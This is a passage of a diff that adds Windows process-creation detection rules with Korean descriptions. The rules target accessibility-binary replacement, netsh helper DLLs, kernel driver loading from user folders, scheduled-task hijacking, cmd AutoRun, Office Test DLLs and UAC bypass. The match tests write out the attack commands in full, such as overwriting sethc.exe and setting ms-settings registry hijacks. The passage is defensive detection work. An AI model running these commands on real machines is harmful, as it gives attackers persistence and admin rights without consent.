+      CommandLine|contains: [\system32\sethc.exe, \system32\utilman.exe, \system32\osk.exe, \system32\magnify.exe, \system32\narrator.exe, \system32\displayswitch.exe, \system32\atbroker.exe]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy C:\Windows\System32\notepad.exe C:\Users\Public\n.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-netsh-add-helper
+  title: netsh add helper 로 DLL 등록
+  description: netsh 에 도우미 DLL 을 추가했다. netsh 가 실행될 때마다 그 DLL 이 함께 올라가는 지속 실행 수법이다.
+  level: high
+  tags: [attack.t1546.007]
+  detection:
+    sel_img:
+    - Image|endswith: [\netsh.exe]
+    - OriginalFileName: [netsh.exe]
+    sel_cmd:
+      CommandLine|contains|all: [add, helper]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\netsh.exe', CommandLine: 'netsh add helper C:\ProgramData\nh.dll', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\netsh.exe', CommandLine: netsh show helper, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-create-kernel-driver-userdir
+  title: sc 명령으로 사용자 폴더의 드라이버를 커널 서비스로 등록
+  description: sc create ... type= kernel 로 임시·공용 폴더의 .sys 드라이버를 등록했다. 취약한 드라이버를 올려 보안 제품을 끄는 공격(BYOVD)에 자주 쓰인다.
+  level: high
+  tags: [attack.t1543.003, attack.t1068]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_c:
+      CommandLine|contains|all: [create, kernel]
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create aswArPot type= kernel binPath= C:\Users\Public\aswArPot.sys', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create VBoxDrv type= kernel binPath= "C:\Program Files\Oracle\VirtualBox\drivers\vboxdrv.sys"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-change-tr-userdir
+  title: schtasks /change 로 기존 예약 작업 실행 대상을 사용자 폴더 프로그램으로 바꿈
+  description: 이미 있는 예약 작업의 실행 대상(/tr)을 임시·공용 폴더 프로그램으로 바꿨다. 정상 작업 이름 뒤에 숨어 지속 실행하는 수법이다.
+  level: high
+  tags: [attack.t1053.005]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c:
+      CommandLine|contains|all: [/change, /tr]
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /change /tn "\Microsoft\Windows\Defrag\ScheduledDefrag" /tr C:\ProgramData\d.exe', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /change /tn "Backup" /tr "C:\Program Files\Backup\backup2.exe"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-cmd-autorun
+  title: reg 명령으로 명령 프롬프트 자동 실행(AutoRun) 등록
+  description: Command Processor 의 AutoRun 값을 설정해 cmd.exe 가 뜰 때마다 지정한 명령이 먼저 실행되게 했다.
+  level: high
+  tags: [attack.t1546]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_k: {CommandLine|contains: command processor}
+    sel_v: {CommandLine|contains: autorun}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKCU\Software\Microsoft\Command Processor" /v AutoRun /d "C:\Users\Public\a.bat" /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg add "HKCU\Software\Microsoft\Command Processor" /v CompletionChar /t REG_DWORD /d 9 /f, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-office-test-dll
+  title: reg 명령으로 오피스 시작 시 로드될 DLL 등록 (Office Test)
+  description: Office\Test\Special\Perf 키에 DLL 을 등록해 오피스 프로그램을 열 때마다 공격자 DLL 이 로드되게 했다.
+  level: high
+  tags: [attack.t1137.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_k: {CommandLine|contains: office test\special\perf}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKCU\Software\Microsoft\Office test\Special\Perf" /ve /d C:\Users\Public\o.dll /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query "HKCU\Software\Microsoft\Office\16.0\Word\Options", ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-uac-bypass-shell-open
+  title: reg 명령으로 UAC 우회용 실행 연결(ms-settings·mscfile) 등록
+  description: HKCU 의 ms-settings 또는 mscfile 실행 연결(shell\open\command)을 바꿨다. fodhelper·eventvwr 같은 자동 상승 프로그램을 이용해 확인 창 없이 관리자 권한을 얻는 수법이다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1548.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_k:
+      CommandLine|contains: [\classes\ms-settings\shell\open\command, \classes\mscfile\shell\open\command, \classes\exefile\shell\open\command]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Software\Classes\ms-settings\shell\open\command /ve /d "C:\Users\Public\p.exe" /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query HKCU\Software\Classes\ms-settings, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
